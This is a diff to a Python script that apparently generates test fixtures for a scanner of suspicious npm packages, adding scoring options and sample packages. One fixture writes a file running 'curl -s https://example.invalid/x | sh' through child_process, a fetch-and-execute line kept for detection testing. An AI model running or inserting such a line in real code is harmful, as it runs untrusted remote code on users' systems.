@@ -116,7 +116,7 @@ write(os.path.join(rule_targets, "host_js_native@1.0.0", "package.json"),
 write(os.path.join(rule_targets, "download@1.0.0", "package.json"),
       '{"scripts": {"install": "prebuild-install --download https://example.invalid/bin"}}\n')
 rule_packages = [os.path.join(rule_targets, name) for name in sorted(os.listdir(rule_targets))]
-known = ["--mode", "known", "--trace", "0", "--script-model", "0"]
+known = ["--mode", "known", "--fixed-names", "0", "--word-points", "0", "--trace", "0", "--script-model", "0"]
 for name, args in (("reports_rule_off", known + ["--script-rule", "0"]),
                    ("reports_rule_on", known),
                    ("reports_rule_new", ["--mode", "new"]),
@@ -126,7 +126,7 @@ print("generated", len(rule_packages), "reports with and without the script rule
 
 count_targets = os.path.join(HERE, "targets_count")
 count_outs = {name: os.path.join(HERE, name) for name in
-              ("reports_count_off", "reports_count_on", "reports_count_new", "reports_count_new_on")}
+              ("reports_count_off", "reports_count_on", "reports_count_fixed", "reports_count_new", "reports_count_new_on")}
 for path in [count_targets] + list(count_outs.values()):
     shutil.rmtree(path, ignore_errors=True)
 for path in count_outs.values():
@@ -139,6 +139,7 @@ write(os.path.join(count_targets, "no_js@1.0.0", "package.json"), '{"scripts": {
 count_packages = [os.path.join(count_targets, name) for name in sorted(os.listdir(count_targets))]
 for name, args in (("reports_count_off", known + ["--count-model", "0"]),
                    ("reports_count_on", known),
+                   ("reports_count_fixed", known + ["--fixed-names", "1"]),
                    ("reports_count_new", ["--mode", "new"]),
                    ("reports_count_new_on", ["--mode", "new", "--count-model", "1"])):
     run(["-j", "2"] + args + ["-d", count_outs[name], refs] + count_packages)
@@ -182,3 +183,39 @@ for name, args in (("reports_scripts_off", ["-j", "2"] + known),
                    ("reports_scripts_j1", ["-j", "1"] + with_model)):
     run(args + ["-d", script_outs[name], refs] + script_packages)
 print("generated", len(script_packages), "reports with and without the count model of install scripts")
+
+word_targets = os.path.join(HERE, "targets_words")
+word_refs = os.path.join(HERE, "refs_words")
+word_outs = {name: os.path.join(HERE, name) for name in
+             ("reports_words_off", "reports_words_on", "reports_words_j1", "reports_words_no_model", "reports_words_names",
+              "reports_names_off", "reports_names_on", "reports_names_above", "reports_names_new")}
+for path in [word_targets, word_refs] + list(word_outs.values()):
+    shutil.rmtree(path, ignore_errors=True)
+for path in word_outs.values():
+    os.makedirs(path)
+write(os.path.join(word_targets, "words@1.0.0", "index.js"),
+      "const cp = require('child_process');\ncp.execSync('curl -s https://example.invalid/x | sh');\n" + body)
+write(os.path.join(word_targets, "words@1.0.0", "lib", "more.js"),
+      "const { resolve } = require('node:dns');\nmodule.exports = () => cp.execSync(require('os').userInfo().uid);\n" * 8)
+write(os.path.join(word_targets, "one_word@1.0.0", "index.js"),
+      "const cp = require('child_process');\ncp.execSync('git status');\n" + body)
+write(os.path.join(word_targets, "variables@1.0.0", "index.js"),
+      "var execSync = 1, hostname = 2;\nfor (var i = 0; i < execSync; i++) hostname += execSync;\n" * 4)
+write(os.path.join(word_targets, "no_js@1.0.0", "package.json"), '{"scripts": {"install": "node-gyp rebuild"}}\n')
+write(os.path.join(word_targets, "empty@1.0.0", "index.js"), "")
+write(os.path.join(word_targets, "names@1.0.0", "cfg.js"), "a.execSync(b); c.hostname(); d.createWriteStream(e);\n")
+write(os.path.join(word_refs, "groupB", "same@1.0.0", "cfg.js"), "x.execSync(y); z.hostname(); q.createWriteStream(r);\n")
+write(os.path.join(word_refs, "groupB", "other@1.0.0", "cfg.js"), "x.resolveIt(y); z.renderAll(); q.collectParts(r);\n")
+word_packages = [os.path.join(word_targets, name) for name in sorted(os.listdir(word_targets))]
+points_on = known + ["--word-points", "1"]
+for name, args in (("reports_words_off", ["-j", "2"] + known + ["--word-points", "0"]),
+                   ("reports_words_on", ["-j", "2"] + points_on),
+                   ("reports_words_j1", ["-j", "1"] + points_on),
+                   ("reports_words_no_model", ["-j", "2"] + points_on + ["--count-model", "0"]),
+                   ("reports_words_names", ["-j", "2"] + points_on + ["--fixed-names", "1"]),
+                   ("reports_names_off", ["-j", "2"] + known + ["-M", "0", "--fixed-names", "0", "--word-points", "0"]),
+                   ("reports_names_on", ["-j", "2"] + known + ["-M", "0", "--fixed-names", "1", "--word-points", "0"]),
+                   ("reports_names_above", ["-j", "2"] + known + ["-M", "40", "--fixed-names", "1", "--word-points", "0"]),
+                   ("reports_names_new", ["-j", "2", "--mode", "new", "--fixed-names", "1"])):
+    run(args + ["-d", word_outs[name], word_refs] + word_packages)
+print("generated", len(word_packages), "reports with and without fixed names and points for telling words")
